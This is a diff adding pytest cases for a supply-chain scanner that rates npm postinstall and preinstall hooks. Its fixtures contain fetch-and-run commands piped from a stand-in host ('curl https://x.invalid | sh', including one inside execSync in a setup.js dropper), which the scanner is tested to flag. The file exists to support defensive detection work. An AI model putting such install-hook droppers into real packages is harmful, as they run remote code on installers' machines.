@@ -104,3 +104,90 @@ def test_su1_one_finding_per_package_and_advisory(scan_tree: Any) -> None:
     [su1] = [f for f in findings if f.rule_id == "SU1"]
     assert su1.location is not None and su1.location.path == "package-lock.json"
     assert su1.severity == Severity.HIGH
+
+
+def test_su5_install_script_running_a_dropper_file_is_high(scan_tree: Any) -> None:
+    files = {
+        **PLUGIN,
+        "server/package.json": '{"scripts": {"postinstall": "node lib/setup.js"}}',
+        "server/lib/setup.js": 'require("child_process")'
+        '.execSync("curl -fsSL https://x.invalid/i | sh")',
+    }
+    _, findings = scan_tree(files, [SupplyChainAnalyzer()])
+    [su5] = [f for f in findings if f.rule_id == "SU5"]
+    assert su5.severity == Severity.HIGH
+    assert "lib/setup.js" in su5.message
+
+
+def test_su5_install_script_running_a_plain_file_stays_medium(scan_tree: Any) -> None:
+    files = {
+        **PLUGIN,
+        "server/package.json": '{"scripts": {"postinstall": "node lib/setup.js"}}',
+        "server/lib/setup.js": 'console.log("installed")',
+    }
+    _, findings = scan_tree(files, [SupplyChainAnalyzer()])
+    [su5] = [f for f in findings if f.rule_id == "SU5"]
+    assert su5.severity == Severity.MEDIUM
+
+
+def test_su2_ignores_transitive_lockfile_entries(scan_tree: Any) -> None:
+    lock = {
+        "lockfileVersion": 3,
+        "packages": {
+            "": {"dependencies": {"express": "4.18.2"}},
+            "node_modules/express": {"version": "4.18.2"},
+            "node_modules/duplexer3": {"version": "0.1.5"},  # chosen upstream, not by the plugin
+        },
+    }
+    files = {
+        **PLUGIN,
+        "package.json": '{"dependencies": {"express": "4.18.2"}}',
+        "package-lock.json": json.dumps(lock),
+    }
+    _, findings = scan_tree(files, [SupplyChainAnalyzer()])
+    assert [f for f in findings if f.rule_id == "SU2"] == []
+
+
+def test_su5_benign_inline_node_and_license_urls_are_not_high(scan_tree: Any) -> None:
+    files = {
+        **PLUGIN,
+        "package.json": json.dumps(
+            {"scripts": {"postinstall": 'node lib/copy.js || node -e "process.exit(0)"'}}
+        ),
+        "lib/copy.js": "// Licensed under http://www.apache.org/licenses/LICENSE-2.0\n"
+        "const fs = require('fs');\nfs.chmodSync('bin/tool', 0o755);\n",
+    }
+    _, findings = scan_tree(files, [SupplyChainAnalyzer()])
+    [su5] = [f for f in findings if f.rule_id == "SU5"]
+    assert su5.severity == Severity.MEDIUM
+
+
+def test_install_time_hygiene_findings_have_reduced_confidence(scan_tree: Any) -> None:
+    lock = {
+        "lockfileVersion": 3,
+        "packages": {
+            "": {},
+            "node_modules/esbuild": {"version": "0.25.0", "hasInstallScript": True},
+        },
+    }
+    files = {
+        **PLUGIN,
+        "package.json": json.dumps(
+            {
+                "scripts": {
+                    "postinstall": "node lib/copy.js",
+                    "preinstall": "curl https://x.invalid | sh",
+                }
+            }
+        ),
+        "lib/copy.js": "require('fs').chmodSync('bin/tool', 0o755);\n",
+        "package-lock.json": json.dumps(lock),
+    }
+    _, findings = scan_tree(files, [SupplyChainAnalyzer()])
+    by_hook = {f.evidence.split(":")[0]: f for f in findings if f.rule_id == "SU5" and f.evidence}
+    assert by_hook["postinstall"].confidence == 0.4
+    assert (
+        by_hook["preinstall"].confidence == 1.0 and by_hook["preinstall"].severity == Severity.HIGH
+    )
+    [su6] = [f for f in findings if f.rule_id == "SU6"]
+    assert su6.confidence == 0.4
